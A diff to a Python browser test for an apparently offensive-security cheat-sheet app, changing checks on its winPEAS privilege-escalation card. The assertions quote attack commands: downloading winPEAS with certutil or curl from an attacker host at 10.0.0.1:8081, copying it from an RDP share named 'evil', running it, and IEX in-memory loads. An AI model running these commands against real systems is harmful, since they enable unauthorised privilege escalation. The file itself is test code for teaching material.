@@ -417,7 +417,7 @@ with atlas(960, 1200) as (page, js, qsa, texts, attrs, errors):
         w['on'] == ['RDP'] and w['steps'][1] == 'cmd /c "echo %TEMP%"' and w['steps'][2] == '' and w['steps'][3] == 'cmd /c "copy \\\\tsclient\\evil\\winPEASx64.exe %TEMP%\\wp.exe"'
         and w['steps'][4] == 'cmd /c "if exist %TEMP%\\wp.exe (echo OK) else (echo MISSING)"' and w['steps'][5] == 'cmd /c "%TEMP%\\wp.exe > %TEMP%\\wp.txt 2>&1"', str(w['steps'][:6]))
     chk('no C:\\Windows\\Temp left on the WinPEAS card, and every on-box line is cmd /c, upload/download, Invoke-Binary or an IEX in-memory load',
-        js("""const L=data.find(i=>i.id==='v3-sa-37').alternatives.filter(a=>!a.step&&a.env!=='kali');
+        js("""const L=data.find(i=>i.id==='v3-sa-37').alternatives.filter(a=>!a.step&&!a.sample&&a.env!=='kali');
             return !L.some(a=>/Windows\\\\Temp/.test(a.cmd))&&L.every(a=>/^(cmd \\/c "|upload |download |Invoke-Binary |powershell -ep bypass -c "IEX|IEX\\()/.test(a.cmd))"""))
     chk('no FIRST LOOK: the card opens on a pointer step to Situational awareness, then TRANSFER',
         js("""const c=document.querySelector('.task-card[data-id="v3-sa-37"]');const b=c.querySelector('.cmd-list > .cmd-block.cmd-step');
@@ -440,8 +440,8 @@ with atlas(960, 1200) as (page, js, qsa, texts, attrs, errors):
     # v4-wpe-read is gone; winPEAS reading lives on v3-sa-37 itself.
     j37 = js("return data.find(i=>i.id==='v3-sa-37')")
     j37b = js("return data.find(i=>i.id==='v3-sa-37b')")
-    chk('v3-sa-37 is winPEAS-only: no PowerUp or Seatbelt commands, no OPTIONAL section',
-        not any('PowerUp' in (a.get('cmd') or '') or 'Seatbelt' in (a.get('cmd') or '') or 'sb.exe' in (a.get('cmd') or '') for a in j37['alternatives'])
+    chk('v3-sa-37 is winPEAS-only: no PowerUp or Seatbelt COMMANDS (sample output blocks may mention them), no OPTIONAL section',
+        not any((not a.get('sample')) and ('PowerUp' in (a.get('cmd') or '') or 'Seatbelt' in (a.get('cmd') or '') or 'sb.exe' in (a.get('cmd') or '')) for a in j37['alternatives'])
         and not any('OPTIONAL' in (a.get('section') or '').upper() for a in j37['alternatives'])
         and 'winPEAS' in j37['title'] and 'PowerUp' not in j37['title'],
         str([s for s in {a.get('section') for a in j37['alternatives']} if s]))
@@ -480,11 +480,12 @@ with atlas(960, 1200) as (page, js, qsa, texts, attrs, errors):
         and any(c == 'cmd /c "taskkill /F /IM wp.exe"' and 'hung >10 min' in t for c, t in sb['fold'])
         and not any(c.startswith(('download ', 'upload ', 'Invoke-Binary')) for c in sb['steps'] + [f for f, _ in sb['fold']]), str(sb['steps']))
     # 2026-12-12: shell route - winPEAS chain intact; Seatbelt lives on v3-sa-37b now
-    chk('shell route on v3-sa-37: winPEAS chain intact, curl/iwr folded; NO Seatbelt lines anywhere on this card',
+    # (sample output blocks may mention Seatbelt as a pointer; those are not commands)
+    chk('shell route on v3-sa-37: winPEAS chain intact, curl/iwr folded; NO Seatbelt COMMANDS anywhere on this card',
         any(c.startswith('cmd /c "certutil -urlcache -f http://10.0.0.1:8081/winPEASx64.exe ') for c in sb['steps'])
         and any(c.startswith('cmd /c "curl http://10.0.0.1:8081/winPEASx64.exe -o ') for c, _ in sb['fold'])
         and any(c.startswith('cmd /c "certutil -urlcache -f http://10.0.0.1:8081/winPEAS.bat') and 'AV' in t for c, t in sb['fold'])
-        and not any('Seatbelt' in c or 'sb.exe' in c for c in sb['steps'] + [f for f, _ in sb['fold']]),
+        and not js("return data.find(i=>i.id==='v3-sa-37').alternatives.some(a=>!a.sample&&!a.step&&(/Seatbelt/.test(a.cmd||'')||/\\bsb\\.exe\\b/.test(a.cmd||'')))"),
         str(sb['steps']))
     chk('no dir-based file check left on any card',
         not js("return data.some(i=>(i.commands||[]).concat(i.alternatives||[]).some(a=>a.cmd.startsWith('cmd /c \\\"dir C:')))"))
